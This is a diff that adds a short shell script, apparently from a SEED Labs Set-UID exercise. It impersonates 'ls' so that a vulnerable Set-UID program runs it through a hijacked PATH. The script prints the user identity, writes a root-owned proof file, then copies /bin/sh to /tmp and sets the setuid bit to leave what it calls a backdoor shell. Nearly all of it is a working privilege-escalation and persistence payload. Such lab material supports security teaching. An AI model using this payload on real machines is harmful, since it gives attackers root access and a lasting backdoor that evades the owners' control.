@@ -1,0 +1,9 @@
+#!/bin/sh
+# Task 6: evil "ls" invoked by the Set-UID program through the hijacked PATH
+echo "*** evil ls called via PATH hijack ***"
+id
+id > /home/seed/161/exp1/pwned_161.txt
+echo "*** root-owned proof file /home/seed/161/exp1/pwned_161.txt written ***"
+cp /bin/sh /tmp/sh161
+chmod 4755 /tmp/sh161
+echo "*** backdoor shell created: /tmp/sh161 ***"
